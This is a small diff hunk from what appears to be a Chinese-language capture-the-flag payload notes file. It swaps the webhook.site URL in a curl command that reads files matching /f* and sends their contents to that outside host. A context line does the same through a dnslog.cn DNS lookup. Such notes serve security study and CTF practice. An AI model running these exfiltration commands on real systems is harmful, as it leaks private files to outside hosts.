@@ -1137,7 +1137,7 @@ curl `cat /f*`.ociqfw.dnslog.cn
 ### 公式
 
 ```shell
-curl https://webhook.site/#!/view/f9280e85-7baa-4f28-8689-4d20879c0792/`cat /f*`
+curl https://webhook.site/#!/view/77a09bea-23d1-4a89-9504-4ec60cf553dd/`cat /f*`
 ```
 
 
